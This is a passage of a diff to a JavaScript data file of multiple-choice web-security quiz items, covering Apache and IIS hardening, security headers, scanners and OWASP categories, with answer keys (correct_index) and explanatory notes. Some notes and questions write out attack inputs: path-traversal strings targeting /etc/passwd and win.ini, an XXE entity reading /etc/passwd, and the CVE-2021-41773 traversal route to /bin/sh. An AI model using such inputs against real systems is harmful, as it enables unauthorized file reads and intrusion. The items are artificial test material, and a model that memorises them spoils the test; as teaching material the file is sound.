+     "origin": "description",
+     "note": "The Secure attribute instructs browsers to send cookies only over HTTPS encrypted channels.",
+     "id_options": [
       "Intrusion prevention system",
       "Secure",
       "Regenerate the session identifier",
       "SameSite"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "The Secure attribute instructs browsers to send cookies only over HTTPS encrypted channels."
+     ]
     }
    ]
   },
@@ -13818,14 +15280,20 @@ window.DESCRIPTION_SOURCE = {
       "What Apache HTTP configuration directive must a system administrator set to suppress detailed web server version banners (Server: Apache/2.4.41 (Ubuntu)) from HTTP response headers?"
      ],
      "options": [
+      "ServerTokens Prod",
+      "ServerTokens Full",
+      "Options -Indexes",
+      "ServerSignature On"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Setting ServerTokens Prod configures Apache to return only Server: Apache without revealing detailed minor version numbers or operating system OS identifiers.",
+     "id_options": [
       "Server-side request forgery",
       "ServerTokens Prod",
       "WPScan",
       ".htaccess"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Setting ServerTokens Prod configures Apache to return only Server: Apache without revealing detailed minor version numbers or operating system OS identifiers."
+     ]
     },
     {
      "number": 40,
@@ -13834,14 +15302,20 @@ window.DESCRIPTION_SOURCE = {
       "What PHP configuration setting in php.ini hides the X-Powered-By: PHP/7.4.3 header from HTTP responses?"
      ],
      "options": [
+      "session.use_cookies = Off",
+      "expose_php = Off",
+      "display_errors = Off",
+      "allow_url_fopen = Off"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "expose_php = Off stops PHP from broadcasting its version in the X-Powered-By HTTP response header.",
+     "id_options": [
       "expose_php = Off",
       "SSH brute force",
       "SQL injection",
       "DNS server hijacking"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "expose_php = Off stops PHP from broadcasting its version in the X-Powered-By HTTP response header."
+     ]
     },
     {
      "number": 41,
@@ -13850,14 +15324,20 @@ window.DESCRIPTION_SOURCE = {
       "What command-line tool provides interactive WebDAV file management capabilities (allowing security analysts to upload, delete, and inspect files over HTTP)?"
      ],
      "options": [
+      "Dirb",
+      "Cadaver",
+      "Nikto",
+      "Netcat"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Cadaver is a command-line WebDAV client for Unix systems supporting upload, download, and file manipulation.",
+     "id_options": [
       "HTTP Request Smuggling",
       "SSH brute force",
       "Cadaver",
       "Document root"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Cadaver is a command-line WebDAV client for Unix systems supporting upload, download, and file manipulation."
+     ]
     },
     {
      "number": 42,
@@ -13866,14 +15346,20 @@ window.DESCRIPTION_SOURCE = {
       "Which open-source web server scanner automatically tests web servers for over 6,700 dangerous files, outdated server versions, and server misconfigurations?"
      ],
      "options": [
+      "SQLmap",
+      "Wireshark",
+      "Nikto",
+      "WPScan"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Nikto is a comprehensive command-line web server scanner designed to perform automated vulnerability checks.",
+     "id_options": [
       "SQL Injection",
       "WPScan",
       "DNS amplification attack",
       "Nikto"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Nikto is a comprehensive command-line web server scanner designed to perform automated vulnerability checks."
+     ]
     },
     {
      "number": 43,
@@ -13882,14 +15368,20 @@ window.DESCRIPTION_SOURCE = {
       "What Windows IIS process handles incoming web requests for a specific IIS Application Pool?"
      ],
      "options": [
+      "svchost.exe",
+      "inetinfo.exe",
+      "lsass.exe",
+      "w3wp.exe"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "w3wp.exe is the worker process that executes web applications running within a specific IIS Application Pool.",
+     "id_options": [
       "Banner grabbing",
       "SSH brute-force attack",
       "w3wp.exe",
       "Web proxy"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "w3wp.exe is the worker process that executes web applications running within a specific IIS Application Pool."
+     ]
     },
     {
      "number": 44,
@@ -13898,14 +15390,20 @@ window.DESCRIPTION_SOURCE = {
       "What HTTP method should be disabled on production web servers to prevent attackers from using HTTP trace requests to capture sensitive cookies (including HttpOnly cookies)?"
      ],
      "options": [
+      "GET / HEAD",
+      "OPTIONS / CONNECT",
+      "POST / PUT",
+      "TRACE / TRACK"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "The TRACE method echoes back the received request payload, enabling Cross-Site Tracing (XST) attacks that extract sensitive HTTP headers.",
+     "id_options": [
       "HTTPS",
       "TRACE / TRACK",
       "Web proxy",
       "ScStoragePathFromUrl WebDAV Buffer Overflow"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "The TRACE method echoes back the received request payload, enabling Cross-Site Tracing (XST) attacks that extract sensitive HTTP headers."
+     ]
     },
     {
      "number": 45,
@@ -13914,14 +15412,20 @@ window.DESCRIPTION_SOURCE = {
       "What configuration file in Apache allows directory-level override of security policies, URL rewrites, and access controls?"
      ],
      "options": [
+      "httpd.conf",
+      ".htaccess",
+      "robots.txt",
+      "web.config"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": ".htaccess files provide directory-level configuration overrides on Apache web servers.",
+     "id_options": [
       "Website defacement",
       "DNS server hijacking",
       ".htaccess",
       "ServerTokens Prod"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": ".htaccess files provide directory-level configuration overrides on Apache web servers."
+     ]
     },
     {
      "number": 46,
@@ -13930,14 +15434,20 @@ window.DESCRIPTION_SOURCE = {
       "What configuration file in Microsoft IIS contains application settings, authentication rules, and HTTP module definitions?"
      ],
      "options": [
+      "httpd.conf",
+      "web.config",
+      ".htaccess",
+      "php.ini"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "web.config is the XML configuration file used by Microsoft IIS to define website settings and module handlers.",
+     "id_options": [
       "Document root",
       "Web cache poisoning attack",
       "web.config",
       "Banner grabbing"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "web.config is the XML configuration file used by Microsoft IIS to define website settings and module handlers."
+     ]
     },
     {
      "number": 47,
@@ -13946,14 +15456,20 @@ window.DESCRIPTION_SOURCE = {
       "What vulnerability arises when a front-end load balancer and a back-end web server interpret Content-Length and Transfer-Encoding headers differently, allowing attackers to tamper with request boundaries?"
      ],
      "options": [
+      "HTTP Request Smuggling",
+      "Web Cache Deception",
+      "HTTP Response Splitting",
+      "Cross-Site Request Forgery"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "HTTP Request Smuggling exploits discrepancies between front-end and back-end HTTP parser implementations (CL.TE or TE.CL).",
+     "id_options": [
       "Directory traversal attack",
       "Web cache poisoning attack",
       "HTTP Request Smuggling",
       "SSH brute-force attack"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "HTTP Request Smuggling exploits discrepancies between front-end and back-end HTTP parser implementations (CL.TE or TE.CL)."
+     ]
     },
     {
      "number": 48,
@@ -13962,14 +15478,20 @@ window.DESCRIPTION_SOURCE = {
       "What command banner grabbing syntax (nc -vv 192.168.1.50 80) allows a security analyst to manually query a web server's HTTP header response?"
      ],
      "options": [
+      "HEAD / HTTP/1.1",
+      "HELO / HTTP/1.1",
+      "GET /admin FTP/1.0",
+      "CONNECT / SMTP/1.1"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Sending HEAD / HTTP/1.1 returns HTTP response headers (including Server banner) without downloading the full message body.",
+     "id_options": [
       "Davtest",
       "HEAD / HTTP/1.1",
       "SSH brute force",
       "ShellPhish"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Sending HEAD / HTTP/1.1 returns HTTP response headers (including Server banner) without downloading the full message body."
+     ]
     },
     {
      "number": 49,
@@ -13978,14 +15500,20 @@ window.DESCRIPTION_SOURCE = {
       "Which dedicated scanner specializes in enumerating WordPress plugins, themes, timthumb scripts, and weak user passwords?"
      ],
      "options": [
+      "SQLmap",
+      "Davtest",
+      "WPScan",
+      "Nikto"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "WPScan is a security scanner crafted specifically for auditing WordPress installations.",
+     "id_options": [
       "X-Frame-Options: DENY (or Content-Security-Policy: frame-ancestors 'none')",
       "Web proxy",
       "WPScan",
       "ServerTokens Prod"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "WPScan is a security scanner crafted specifically for auditing WordPress installations."
+     ]
     },
     {
      "number": 50,
@@ -13994,14 +15522,20 @@ window.DESCRIPTION_SOURCE = {
       "Why should a web server's default installation files (e.g., Apache manual pages, sample CGI scripts, IIS welcome pages) be removed immediately upon deployment?"
      ],
      "options": [
+      "Default files prevent the web server from writing access logs",
+      "Default files disclose web server software versions and may contain known vulnerable sample scripts",
+      "Default files consume the pool of available session IDs",
+      "Default files slow down TLS negotiation with every client"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Default files provide attackers with precise version identification and known attack paths via unpatched sample CGIs.",
+     "id_options": [
       "To store and deliver web resources in response to client requests",
       "The attacker may gain unauthorized access, modify hosted content, or compromise server resources",
       "Apache Path Traversal and Remote Code Execution (CVE-2021-41773)",
       "Default files disclose web server software versions and may contain known vulnerable sample scripts"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Default files provide attackers with precise version identification and known attack paths via unpatched sample CGIs."
+     ]
     },
     {
      "number": 51,
@@ -14010,14 +15544,20 @@ window.DESCRIPTION_SOURCE = {
       "What defensive web server setting prevents users from viewing directory file indices when accessing an unindexed directory URL (http://example.com/images/)?"
      ],
      "options": [
+      "Enabling Directory Browsing (Options +Indexes in Apache)",
+      "Disabling Directory Browsing (Options -Indexes in Apache)",
+      "Enabling ServerSignature in Apache",
+      "Setting a custom robots.txt file"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Disabling directory browsing ensures web servers return 403 Forbidden instead of listing directory contents.",
+     "id_options": [
       "HTTP",
       "Disabling Directory Browsing (Options -Indexes in Apache)",
       "Web proxy",
       "web.config"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Disabling directory browsing ensures web servers return 403 Forbidden instead of listing directory contents."
+     ]
     },
     {
      "number": 52,
@@ -14026,14 +15566,20 @@ window.DESCRIPTION_SOURCE = {
       "What open-source vulnerability scanner is designed to test WebDAV implementations by automatically attempting to upload test files across various extensions?"
      ],
      "options": [
+      "Davtest",
+      "Gobuster",
+      "WPScan",
+      "Nikto"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Davtest checks WebDAV-enabled servers by attempting file uploads and reporting execution permissions.",
+     "id_options": [
       ".htaccess",
       "DNS server hijacking",
       "Davtest",
       "HTTP Request Smuggling"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Davtest checks WebDAV-enabled servers by attempting file uploads and reporting execution permissions."
+     ]
     },
     {
      "number": 53,
@@ -14042,14 +15588,20 @@ window.DESCRIPTION_SOURCE = {
       "Which HTTP security header instructs web browsers to block pages from loading inside <frame>, <iframe>, or <object> elements, protecting websites from Clickjacking attacks?"
      ],
      "options": [
+      "X-Content-Type-Options: nosniff",
+      "Strict-Transport-Security: max-age",
+      "X-XSS-Protection: 1; mode=block",
+      "X-Frame-Options: DENY / SAMEORIGIN"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "X-Frame-Options prevents clickjacking by restricting framing permissions.",
+     "id_options": [
       "SQL injection",
       "X-Frame-Options: DENY / SAMEORIGIN",
       "Server-side request forgery",
       "Document root"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "X-Frame-Options prevents clickjacking by restricting framing permissions."
+     ]
     },
     {
      "number": 54,
@@ -14058,14 +15610,20 @@ window.DESCRIPTION_SOURCE = {
       "What vulnerability in IIS 6.0 enabled unauthenticated Remote Code Execution via a buffer overflow in the WebDAV PROPFIND header handling routine (CVE-2017-7269)?"
      ],
      "options": [
+      "HTTP.sys Range Header Overflow",
+      "Unicode Directory Traversal",
+      "ScStoragePathFromUrl WebDAV Buffer Overflow",
+      "Shellshock CGI Environment Overflow"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "CVE-2017-7269 is a famous buffer overflow in IIS 6.0 WebDAV service processing PROPFIND requests.",
+     "id_options": [
       "X-Frame-Options: DENY (or Content-Security-Policy: frame-ancestors 'none')",
       "ScStoragePathFromUrl WebDAV Buffer Overflow",
       "Server-side request forgery",
       "HTTP Request Smuggling"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "CVE-2017-7269 is a famous buffer overflow in IIS 6.0 WebDAV service processing PROPFIND requests."
+     ]
     },
     {
      "number": 55,
@@ -14074,14 +15632,20 @@ window.DESCRIPTION_SOURCE = {
       "What web attack uses 'dot-dot-slash' (../) sequence sequences in HTTP requests to escape the web root directory and read arbitrary files from the server's underlying filesystem?"
      ],
      "options": [
+      "Cross-Site Scripting / Script Injection Attack",
+      "HTTP Response Splitting / CRLF Attack",
+      "Directory Traversal / Path Traversal Attack",
+      "Server-Side Request Forgery / Internal Pivot Attack"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "If input parameters used to fetch files (e.g., view.php?file=report.pdf) are not validated, an attacker injects ../../../../etc/passwd or ..\\..\\Windows\\win.ini to escape the web root (C:\\Inetpub\\wwwroot or /var/www/html) and read sensitive configuration files.",
+     "id_options": [
       "Directory Traversal / Path Traversal Attack",
       "Top-level root directory",
       "Virtual document tree",
       "Document root"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "If input parameters used to fetch files (e.g., view.php?file=report.pdf) are not validated, an attacker injects ../../../../etc/passwd or ..\\..\\Windows\\win.ini to escape the web root (C:\\Inetpub\\wwwroot or /var/www/html) and read sensitive configuration files."
+     ]
     },
     {
      "number": 56,
@@ -14090,14 +15654,20 @@ window.DESCRIPTION_SOURCE = {
       "What HTTP response header should be configured to prevent clickjacking attacks by instructing web browsers never to render a page inside an <iframe>?"
      ],
      "options": [
+      "X-Frame-Options: DENY (or Content-Security-Policy: frame-ancestors 'none')",
+      "Access-Control-Allow-Origin: *",
+      "Strict-Transport-Security: max-age=31536000",
+      "X-Content-Type-Options: nosniff"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Clickjacking tricks users into clicking transparent iframe layers positioned above legitimate buttons. Setting X-Frame-Options: DENY instructs compliant browsers to refuse framing of the website, completely neutralizing framing attacks.",
+     "id_options": [
       "ServerTokens Prod",
       "Hybrid attack",
       "Nikto",
       "X-Frame-Options: DENY (or Content-Security-Policy: frame-ancestors 'none')"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Clickjacking tricks users into clicking transparent iframe layers positioned above legitimate buttons. Setting X-Frame-Options: DENY instructs compliant browsers to refuse framing of the website, completely neutralizing framing attacks."
+     ]
     },
     {
      "number": 57,
@@ -14106,14 +15676,20 @@ window.DESCRIPTION_SOURCE = {
       "What defensive server configuration practice strips software version numbers from HTTP Server response headers to hinder reconnaissance?"
      ],
      "options": [
+      "Banner Grabbing Suppression / Server Masking",
+      "Directory Browsing / Index Listing",
+      "Verbose Error Handling / Debug Mode",
+      "Server Load Balancing / Failover"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Web servers by default announce their exact version in HTTP response headers (e.g., Server: Apache/2.4.49 (Unix)). In Apache, setting ServerTokens Prod and ServerSignature Off (or using URL rewrite masks in IIS/Nginx) prevents automated scanners from identifying exact CVE matches.",
+     "id_options": [
       "SSH brute-force attack",
       "Web server misconfiguration",
       "X-Frame-Options: DENY / SAMEORIGIN",
       "Banner Grabbing Suppression / Server Masking"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Web servers by default announce their exact version in HTTP response headers (e.g., Server: Apache/2.4.49 (Unix)). In Apache, setting ServerTokens Prod and ServerSignature Off (or using URL rewrite masks in IIS/Nginx) prevents automated scanners from identifying exact CVE matches."
+     ]
     },
     {
      "number": 58,
@@ -14122,14 +15698,20 @@ window.DESCRIPTION_SOURCE = {
       "What critical vulnerability in Apache HTTP Server versions 2.4.49 and 2.4.50 allowed remote attackers to bypass path normalization and execute remote code via percent-encoded path traversal?"
      ],
      "options": [
+      "Apache Path Traversal and Remote Code Execution (CVE-2021-41773)",
+      "Shellshock Bash Environment Injection (CVE-2014-6271)",
+      "Log4Shell JNDI Remote Code Execution (CVE-2021-44228)",
+      "Heartbleed OpenSSL Memory Disclosure (CVE-2014-0160)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "A flaw in path normalization allowed attackers to supply payload sequences containing percent-encoded dots (.%2e/). If cgi-bin was enabled, the traversal reached /bin/sh, allowing unauthenticated attackers to execute arbitrary shell commands via HTTP POST requests.",
+     "id_options": [
       "The attacker may gain unauthorized access, modify hosted content, or compromise server resources",
       "Apache Path Traversal and Remote Code Execution (CVE-2021-41773)",
       "To store and deliver web resources in response to client requests",
       "Default files disclose web server software versions and may contain known vulnerable sample scripts"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "A flaw in path normalization allowed attackers to supply payload sequences containing percent-encoded dots (.%2e/). If cgi-bin was enabled, the traversal reached /bin/sh, allowing unauthenticated attackers to execute arbitrary shell commands via HTTP POST requests."
+     ]
     },
     {
      "number": 59,
@@ -15894,14 +17476,20 @@ window.DESCRIPTION_SOURCE = {
       "What client-side security header instructs web browsers to restrict the sources from which scripts, stylesheets, and images can be loaded and executed?"
      ],
      "options": [
+      "HTTP Strict Transport Security (HSTS)",
+      "X-Content-Type-Options",
+      "Cross-Origin Resource Sharing (CORS)",
+      "Content-Security-Policy (CSP)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Content Security Policy (CSP) is an HTTP header that allows site operators to restrict the resources (such as JavaScript, CSS, Images) that the browser is allowed to load.",
+     "id_options": [
       "Content-Security-Policy (CSP)",
       "XML External Entity (XXE) Injection",
       "A10 – insufficient logging and monitoring",
       "Nikto"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Content Security Policy (CSP) is an HTTP header that allows site operators to restrict the resources (such as JavaScript, CSS, Images) that the browser is allowed to load."
+     ]
     },
     {
      "number": 177,
@@ -15910,14 +17498,20 @@ window.DESCRIPTION_SOURCE = {
       "What defensive mechanism requires generating a unique, cryptographically random token for each user session and validating it on every state-changing POST request to prevent CSRF attacks?"
      ],
      "options": [
+      "Synchronizer Token Pattern (Anti-CSRF Tokens)",
+      "CAPTCHA on the Login Page",
+      "SameSite Cookie Omission",
+      "HTTP Basic Authentication"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "The Synchronizer Token Pattern protects against CSRF by embedding an unguessable token in forms that must match the user's server-side session state.",
+     "id_options": [
       "Insecure Deserialization",
       "Synchronizer Token Pattern (Anti-CSRF Tokens)",
       "Intruder tool",
       "Context-Aware Output Encoding / Entity Encoding"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "The Synchronizer Token Pattern protects against CSRF by embedding an unguessable token in forms that must match the user's server-side session state."
+     ]
     },
     {
      "number": 178,
@@ -15926,14 +17520,20 @@ window.DESCRIPTION_SOURCE = {
       "What type of XSS vulnerability occurs when client-side JavaScript reads data from an un-sanitized source (e.g., document.location.hash) and writes it directly to an execution sink (e.g., document.write() or innerHTML) without involving server-side rendering?"
      ],
      "options": [
+      "DOM-based XSS",
+      "Stored XSS",
+      "Reflected XSS",
+      "Blind XSS"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "DOM-based XSS occurs entirely within the client-side browser DOM when executable sinks consume untrusted DOM sources.",
+     "id_options": [
       "Insufficient Logging and Monitoring",
       "Burp Suite",
       "DOM-based XSS",
       "Parameter tampering"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "DOM-based XSS occurs entirely within the client-side browser DOM when executable sinks consume untrusted DOM sources."
+     ]
     },
     {
      "number": 179,
@@ -15942,14 +17542,20 @@ window.DESCRIPTION_SOURCE = {
       "What command-line tool uses community-driven YAML templates to perform fast, targeted vulnerability scans against web applications and infrastructure?"
      ],
      "options": [
+      "Nmap",
+      "Nuclei",
+      "Metasploit",
+      "Nikto"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Nuclei is a popular fast vulnerability scanner that uses template files written in YAML to detect security flaws.",
+     "id_options": [
       "Nuclei",
       "Context-Aware Output Encoding / Entity Encoding",
       "FileVault",
       "Cross-site Scripting (XSS)"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Nuclei is a popular fast vulnerability scanner that uses template files written in YAML to detect security flaws."
+     ]
     },
     {
      "number": 180,
@@ -15958,14 +17564,20 @@ window.DESCRIPTION_SOURCE = {
       "What parameter in php.ini MUST be enabled (On) for Remote File Inclusion (RFI) vulnerabilities to be successfully exploited on PHP-based web applications?"
      ],
      "options": [
+      "display_errors",
+      "allow_url_include",
+      "file_uploads",
+      "register_globals"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "allow_url_include = On permits PHP file inclusion functions (include, require) to execute code from external HTTP/FTP URLs.",
+     "id_options": [
       "Ffuf",
       "A7 – cross-site scripting (XSS)",
       "allow_url_include",
       "Stored XSS"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "allow_url_include = On permits PHP file inclusion functions (include, require) to execute code from external HTTP/FTP URLs."
+     ]
     },
     {
      "number": 181,
@@ -15974,14 +17586,20 @@ window.DESCRIPTION_SOURCE = {
       "What high-speed web directory and parameter fuzzing command-line tool written in Go allows penetration testers to perform rapid URL discovery using wordlists (ffuf -u http://target/FUZZ -w wordlist.txt)?"
      ],
      "options": [
+      "Nikto",
+      "Nuclei",
+      "Ffuf",
+      "SQLmap"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Ffuf (Fuzz Faster Fool) is a high-speed web fuzzer designed for directory, parameter, and header discovery.",
+     "id_options": [
       "SQL Injection",
       "Stored XSS",
       "Ffuf",
       "A01:2021 - Broken Access Control"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Ffuf (Fuzz Faster Fool) is a high-speed web fuzzer designed for directory, parameter, and header discovery."
+     ]
     },
     {
      "number": 182,
@@ -15990,14 +17608,20 @@ window.DESCRIPTION_SOURCE = {
       "What security principle dictates that developers should convert untrusted input into a safe form where the browser interprets HTML tags as text data rather than executable code?"
      ],
      "options": [
+      "Transport Layer Encryption",
+      "Server-Side Input Length Limiting",
+      "Context-Aware Output Encoding / Entity Encoding",
+      "Parameterized Query Binding"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Output Encoding converts characters like < and > into HTML entities (&lt; and &gt;), forcing browsers to render them safely as text.",
+     "id_options": [
       "Content-Security-Policy (CSP)",
       "php.ini",
       "Injection Flaws",
       "Context-Aware Output Encoding / Entity Encoding"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Output Encoding converts characters like < and > into HTML entities (&lt; and &gt;), forcing browsers to render them safely as text."
+     ]
     },
     {
      "number": 183,
@@ -16006,14 +17630,20 @@ window.DESCRIPTION_SOURCE = {
       "Which tool allows security researchers to inspect, send, and automate API calls using REST, SOAP, or GraphQL specifications?"
      ],
      "options": [
+      "Wireshark",
+      "Postman",
+      "Hashcat",
+      "Nmap"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Postman is an API platform used for building, testing, and debugging web APIs.",
+     "id_options": [
       "Cross-Site Scripting",
       "A4 – XML External Entity (XXE)",
       "Postman",
       "Content-Security-Policy (CSP)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Postman is an API platform used for building, testing, and debugging web APIs."
+     ]
     },
     {
      "number": 184,
@@ -16022,14 +17652,20 @@ window.DESCRIPTION_SOURCE = {
       "What vulnerability standard describes applications that automatically deserialize untrusted binary or JSON object streams, allowing attackers to achieve Remote Code Execution?"
      ],
      "options": [
+      "Security Logging Failure (OWASP A09)",
+      "Broken Access Control (OWASP A01)",
+      "Insecure Deserialization (OWASP A08)",
+      "Cryptographic Failure (OWASP A02)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Insecure Deserialization occurs when an application processes untrusted serialized object data, enabling RCE or gadget chain execution.",
+     "id_options": [
       "DOM-based XSS",
       "Intruder tool",
       "Reflected XSS",
       "Insecure Deserialization (OWASP A08)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Insecure Deserialization occurs when an application processes untrusted serialized object data, enabling RCE or gadget chain execution."
+     ]
     },
     {
      "number": 185,
@@ -16038,14 +17674,20 @@ window.DESCRIPTION_SOURCE = {
       "What OWASP classification encompasses security flaws resulting from unpatched third-party open-source libraries, frameworks, or dependencies (e.g., Log4j)?"
      ],
      "options": [
+      "A04: Insecure Design",
+      "A05: Security Misconfiguration",
+      "A06: Vulnerable and Outdated Components",
+      "A08: Software and Data Integrity Failures"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "OWASP A06 covers risks associated with using outdated, unpatched, or vulnerable software components and dependencies.",
+     "id_options": [
       "XML External Entity",
       "CyberChef",
       "A7 – cross-site scripting (XSS)",
       "A06: Vulnerable and Outdated Components"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "OWASP A06 covers risks associated with using outdated, unpatched, or vulnerable software components and dependencies."
+     ]
     },
     {
      "number": 186,
@@ -16054,14 +17696,20 @@ window.DESCRIPTION_SOURCE = {
       "What OWASP Software Composition Analysis (SCA) tool detects publicly disclosed vulnerabilities (CVEs) in project dependencies during software build pipelines?"
      ],
      "options": [
+      "OWASP Dependency-Check",
+      "OWASP Amass",
+      "OWASP Juice Shop",
+      "OWASP ZAP"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "OWASP Dependency-Check scans project dependencies to identify known vulnerable third-party libraries.",
+     "id_options": [
       "SameSite Attribute (SameSite=Strict or SameSite=Lax)",
       "OWASP Dependency-Check",
       "A7 – cross-site scripting (XSS)",
       "Repeater tool"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "OWASP Dependency-Check scans project dependencies to identify known vulnerable third-party libraries."
+     ]
     },
     {
      "number": 187,
@@ -16070,14 +17718,20 @@ window.DESCRIPTION_SOURCE = {
       "What cross-origin mechanism uses HTTP response headers (Access-Control-Allow-Origin: *) to control which external domains are permitted to read web application responses?"
      ],
      "options": [
+      "Same-Origin Policy Disabling via JSONP",
+      "Content Security Policy (CSP)",
+      "Cross-Origin Resource Sharing (CORS)",
+      "HTTP Strict Transport Security (HSTS)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "CORS defines HTTP headers that allow servers to specify which origin domains can access their resources.",
+     "id_options": [
       "Cross-Origin Resource Sharing (CORS)",
       "Insecure Deserialization (OWASP A08)",
       "Cross-site scripting (XSS)",
       "Intruder tool"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "CORS defines HTTP headers that allow servers to specify which origin domains can access their resources."
+     ]
     },
     {
      "number": 188,
@@ -16086,14 +17740,20 @@ window.DESCRIPTION_SOURCE = {
       "What vulnerability allows an attacker to manipulate an XML input document to include external entity references (<!ENTITY xxe SYSTEM \"file:///etc/passwd\">) that read sensitive system files?"
      ],
      "options": [
+      "XPath Injection",
+      "XML External Entity (XXE) Injection",
+      "Cross-Site Scripting (XSS)",
+      "Server-Side Includes Injection"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "XXE Injection targets misconfigured XML parsers evaluating external entity references, leading to file disclosure or SSRF.",
+     "id_options": [
       "Insecure Direct Object Reference (IDOR)",
       "XML External Entity (XXE) Injection",
       "DOM-based XSS",
       "allow_url_include"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "XXE Injection targets misconfigured XML parsers evaluating external entity references, leading to file disclosure or SSRF."
+     ]
     },
     {
      "number": 189,
@@ -16102,14 +17762,20 @@ window.DESCRIPTION_SOURCE = {
       "What is the primary defensive mitigation against XML External Entity (XXE) Injection attacks in web application XML parsers?"
      ],
      "options": [
+      "Disabling External Entity Resolution (DOCTYPE and DTD processing) in the XML parser",
+      "Increasing the maximum size of XML documents accepted",
+      "Encrypting the XML document with AES before parsing it",
+      "Filtering the word \"passwd\" from the HTTP response"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Disabling DTD execution and external entity resolution in XML parsers completely prevents XXE attacks.",
+     "id_options": [
       "Using wget to perform banner grabbing on the webserver",
       "Insecure Deserialization (OWASP A08:2021 - Software and Data Integrity Failures)",
       "Ensure that the web config files for each application contain sensitive information",
       "Disabling External Entity Resolution (DOCTYPE and DTD processing) in the XML parser"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Disabling DTD execution and external entity resolution in XML parsers completely prevents XXE attacks."
+     ]
     },
     {
      "number": 190,
@@ -16118,14 +17784,20 @@ window.DESCRIPTION_SOURCE = {
       "What browser-accessible web application, known as the \"Cyber Swiss Army Knife\", allows security analysts to dynamically perform chaining operations for encoding, decoding, hashing, and encryption?"
      ],
      "options": [
+      "CyberChef",
+      "Hashcat",
+      "Burp Decoder Pro",
+      "GnuPG"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "CyberChef (developed by GCHQ) is an open-source web application for analyzing and manipulating data formats, encodings, and ciphers.",
+     "id_options": [
       "A6 – Security misconfiguration",
       "FileVault",
       "Insecure Deserialization (OWASP A08)",
       "CyberChef"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "CyberChef (developed by GCHQ) is an open-source web application for analyzing and manipulating data formats, encodings, and ciphers."
+     ]
     },
     {
      "number": 191,
@@ -16134,14 +17806,20 @@ window.DESCRIPTION_SOURCE = {
       "Why should the security analyst disable/remove unnecessary ISAPI filters?"
      ],
      "options": [
+      "To defend against wireless attacks",
+      "To defend against social engineering attacks",
+      "To defend against jailbreaking",
+      "To defend against webserver attacks"
+     ],
+     "correct_index": 3,
+     "origin": "description",
